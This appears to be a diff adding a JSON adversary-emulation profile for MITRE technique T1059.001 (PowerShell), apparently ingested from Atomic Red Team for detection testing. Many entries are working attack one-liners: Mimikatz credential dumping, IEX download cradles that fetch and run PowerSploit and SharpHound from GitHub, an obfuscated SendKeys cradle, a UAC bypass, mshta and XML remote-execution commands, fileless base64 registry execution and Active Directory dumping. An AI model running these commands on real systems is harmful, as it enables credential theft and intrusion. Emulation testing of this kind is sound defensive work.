@@ -1,0 +1,212 @@
+{
+  "profile_id": "profile_t1059_001",
+  "name": "T1059.001: Command and Scripting Interpreter: PowerShell",
+  "tactical_phase": "Execution",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1059.001.",
+  "technique_ids": [
+    "T1059.001"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13,
+    14,
+    15,
+    16,
+    17,
+    18,
+    19,
+    20,
+    21,
+    22
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Mimikatz",
+      "auto_generated_guid": "f3132740-55bc-48c4-bcc0-758a459cd027",
+      "executor": "powershell",
+      "command": "Import-Module \"#{mimpath}\"\nInvoke-Mimikatz -DumpCreds\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Run BloodHound from local disk",
+      "auto_generated_guid": "a21bb23e-e677-4ee7-af90-6931b57b6350",
+      "executor": "powershell",
+      "command": "import-module \"PathToAtomicsFolder\\..\\ExternalPayloads\\SharpHound.ps1\"\ntry { Invoke-BloodHound -OutputDirectory $env:Temp }\ncatch { $_; exit $_.Exception.HResult}\nStart-Sleep 5\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Run Bloodhound from Memory using Download Cradle",
+      "auto_generated_guid": "bf8c1441-4674-4dab-8e4e-39d93d08f9b7",
+      "executor": "powershell",
+      "command": "write-host \"Remote download of SharpHound.ps1 into memory, followed by execution of the script\" -ForegroundColor Cyan\nIEX (New-Object Net.Webclient).DownloadString('https://raw.githubusercontent.com/BloodHoundAD/BloodHound/804503962b6dc554ad7d324cfa7f2b4a566a14e2/Ingestors/SharpHound.ps1');\nInvoke-BloodHound -OutputDirectory $env:Temp\nStart-Sleep 5\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Mimikatz - Cradlecraft PsSendKeys",
+      "auto_generated_guid": "af1800cf-9f9d-4fd1-a709-14b1e6de020d",
+      "executor": "powershell",
+      "command": "$url='https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f650520c4b1004daf8b3ec08007a0b945b91253a/Exfiltration/Invoke-Mimikatz.ps1';$wshell=New-Object -ComObject WScript.Shell;$reg='HKCU:\\Software\\Microsoft\\Notepad';$app='Notepad';$props=(Get-ItemProperty $reg);[Void][System.Reflection.Assembly]::LoadWithPartialName('System.Windows.Forms');@(@('iWindowPosY',([String]([System.Windows.Forms.Screen]::AllScreens)).Split('}')[0].Split('=')[5]),@('StatusBar',0))|ForEach{SP $reg (Item Variable:_).Value[0] (Variable _).Value[1]};$curpid=$wshell.Exec($app).ProcessID;While(!($title=GPS|?{(Item Variable:_).Value.id-ieq$curpid}|ForEach{(Variable _).Value.MainWindowTitle})){Start-Sleep -Milliseconds 500};While(!$wshell.AppActivate($title)){Start-Sleep -Milliseconds 500};$wshell.SendKeys('^o');Start-Sleep -Milliseconds 500;@($url,(' '*1000),'~')|ForEach{$wshell.SendKeys((Variable _).Value)};$res=$Null;While($res.Length -lt 2){[Windows.Forms.Clipboard]::Clear();@('^a','^c')|ForEach{$wshell.SendKeys((Item Variable:_).Value)};Start-Sleep -Milliseconds 500;$res=([Windows.Forms.Clipboard]::GetText())};[Windows.Forms.Clipboard]::Clear();@('%f','x')|ForEach{$wshell.SendKeys((Variable _).Value)};If(GPS|?{(Item Variable:_).Value.id-ieq$curpid}){@('{TAB}','~')|ForEach{$wshell.SendKeys((Item Variable:_).Value)}};@('iWindowPosDY','iWindowPosDX','iWindowPosY','iWindowPosX','StatusBar')|ForEach{SP $reg (Item Variable:_).Value $props.((Variable _).Value)};IEX($res);invoke-mimikatz -dumpcr\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Invoke-AppPathBypass",
+      "auto_generated_guid": "06a220b6-7e29-4bd8-9d07-5b4d86742372",
+      "executor": "command_prompt",
+      "command": "Powershell.exe \"IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/enigma0x3/Misc-PowerShell-Stuff/a0dfca7056ef20295b156b8207480dc2465f94c3/Invoke-AppPathBypass.ps1'); Invoke-AppPathBypass -Payload 'C:\\Windows\\System32\\cmd.exe'\"\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Powershell MsXml COM object - with prompt",
+      "auto_generated_guid": "388a7340-dbc1-4c9d-8e59-b75ad8c6d5da",
+      "executor": "command_prompt",
+      "command": "powershell.exe -exec bypass -noprofile \"$comMsXml=New-Object -ComObject MsXml2.ServerXmlHttp;$comMsXml.Open('GET','#{url}',$False);$comMsXml.Send();IEX $comMsXml.ResponseText\"\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Powershell XML requests",
+      "auto_generated_guid": "4396927f-e503-427b-b023-31049b9b09a6",
+      "executor": "command_prompt",
+      "command": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -exec bypass -noprofile \"$Xml = (New-Object System.Xml.XmlDocument);$Xml.Load('#{url}');$Xml.command.a.execute | IEX\"\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Powershell invoke mshta.exe download",
+      "auto_generated_guid": "8a2ad40b-12c7-4b25-8521-2737b0a415af",
+      "executor": "command_prompt",
+      "command": "C:\\Windows\\system32\\cmd.exe /c \"mshta.exe javascript:a=GetObject('script:#{url}').Exec();close()\"\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Powershell Invoke-DownloadCradle",
+      "auto_generated_guid": "cc50fa2a-a4be-42af-a88f-e347ba0bf4d7",
+      "executor": "manual",
+      "command": ""
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "PowerShell Fileless Script Execution",
+      "auto_generated_guid": "fa050f5e-bc75-4230-af73-b6fd7852cd73",
+      "executor": "powershell",
+      "command": "# Encoded payload in next command is the following \"Set-Content -path \"$env:SystemRoot/Temp/art-marker.txt\" -value \"Hello from the Atomic Red Team\"\"\nreg.exe add \"HKEY_CURRENT_USER\\Software\\Classes\\AtomicRedTeam\" /v ART /t REG_SZ /d \"U2V0LUNvbnRlbnQgLXBhdGggIiRlbnY6U3lzdGVtUm9vdC9UZW1wL2FydC1tYXJrZXIudHh0IiAtdmFsdWUgIkhlbGxvIGZyb20gdGhlIEF0b21pYyBSZWQgVGVhbSI=\" /f\niex ([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String((gp 'HKCU:\\Software\\Classes\\AtomicRedTeam').ART)))\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "NTFS Alternate Data Stream Access",
+      "auto_generated_guid": "8e5c5532-1181-4c1d-bb79-b3a9f5dbd680",
+      "executor": "powershell",
+      "command": "Add-Content -Path #{ads_file} -Value 'Write-Host \"Stream Data Executed\"' -Stream 'streamCommand'\n$streamcommand = Get-Content -Path #{ads_file} -Stream 'streamcommand'\nInvoke-Expression $streamcommand\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "PowerShell Session Creation and Use",
+      "auto_generated_guid": "7c1acec2-78fa-4305-a3e0-db2a54cddecd",
+      "executor": "powershell",
+      "command": "New-PSSession -ComputerName #{hostname_to_connect}\nTest-Connection $env:COMPUTERNAME\nSet-Content -Path $env:TEMP\\T1086_PowerShell_Session_Creation_and_Use -Value \"T1086 PowerShell Session Creation and Use\"\nGet-Content -Path $env:TEMP\\T1086_PowerShell_Session_Creation_and_Use\nRemove-Item -Force $env:TEMP\\T1086_PowerShell_Session_Creation_and_Use\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "ATHPowerShellCommandLineParameter -Command parameter variations",
+      "auto_generated_guid": "686a9785-f99b-41d4-90df-66ed515f81d7",
+      "executor": "powershell",
+      "command": "Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -CommandParamVariation #{command_param_variation} -Execute -ErrorAction Stop"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "ATHPowerShellCommandLineParameter -Command parameter variations with encoded arguments",
+      "auto_generated_guid": "1c0a870f-dc74-49cf-9afc-eccc45e58790",
+      "executor": "powershell",
+      "command": "Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -CommandParamVariation #{command_param_variation} -UseEncodedArguments -EncodedArgumentsParamVariation #{encoded_arguments_param_variation} -Execute -ErrorAction Stop"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "ATHPowerShellCommandLineParameter -EncodedCommand parameter variations",
+      "auto_generated_guid": "86a43bad-12e3-4e85-b97c-4d5cf25b95c3",
+      "executor": "powershell",
+      "command": "Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -EncodedCommandParamVariation #{encoded_command_param_variation} -Execute -ErrorAction Stop"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "ATHPowerShellCommandLineParameter -EncodedCommand parameter variations with encoded arguments",
+      "auto_generated_guid": "0d181431-ddf3-4826-8055-2dbf63ae848b",
+      "executor": "powershell",
+      "command": "Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -EncodedCommandParamVariation #{encoded_command_param_variation} -UseEncodedArguments -EncodedArgumentsParamVariation #{encoded_arguments_param_variation} -Execute -ErrorAction Stop"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "PowerShell Command Execution",
+      "auto_generated_guid": "a538de64-1c74-46ed-aa60-b995ed302598",
+      "executor": "command_prompt",
+      "command": "powershell.exe -e  #{obfuscated_code}\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "PowerShell Invoke Known Malicious Cmdlets",
+      "auto_generated_guid": "49eb9404-5e0f-4031-a179-b40f7be385e3",
+      "executor": "powershell",
+      "command": "$malcmdlets = #{Malicious_cmdlets}\nforeach ($cmdlets in $malcmdlets) {\n    \"function $cmdlets { Write-Host Pretending to invoke $cmdlets }\"}\nforeach ($cmdlets in $malcmdlets) {\n    $cmdlets}\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "PowerUp Invoke-AllChecks",
+      "auto_generated_guid": "1289f78d-22d2-4590-ac76-166737e1811b",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\niex(iwr https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/d943001a7defb5e0d1657085a77a0e78609be58f/Privesc/PowerUp.ps1 -UseBasicParsing)\nInvoke-AllChecks\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "Abuse Nslookup with DNS Records",
+      "auto_generated_guid": "999bff6d-dc15-44c9-9f5c-e1051bfc86e1",
+      "executor": "powershell",
+      "command": "# creating a custom nslookup function that will indeed call nslookup but forces the result to be \"whoami\"\n# this would not be part of a real attack but helpful for this simulation\nfunction nslookup  { &\"$env:windir\\system32\\nslookup.exe\" @args | Out-Null; @(\"\",\"whoami\")}\npowershell .(nslookup -q=txt example.com 8.8.8.8)[-1]\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "SOAPHound - Dump BloodHound Data",
+      "auto_generated_guid": "6a5b2a50-d037-4879-bf01-43d4d6cbf73f",
+      "executor": "powershell",
+      "command": "#{soaphound_path} --user #{user} --password #{password} --domain #{domain} --dc #{dc} --bhdump --cachefilename #{cachefilename} --outputdirectory #{outputdirectory}\n"
+    },
+    {
+      "technique_id": "T1059.001",
+      "technique_name": "Command and Scripting Interpreter: PowerShell",
+      "name": "SOAPHound - Build Cache",
+      "auto_generated_guid": "4099086c-1470-4223-8085-8186e1ed5948",
+      "executor": "powershell",
+      "command": "#{soaphound_path} --user $(#{user})@$(#{domain}) --password #{password} --dc #{dc} --buildcache --cachefilename #{cachefilename}\n"
+    }
+  ]
+}
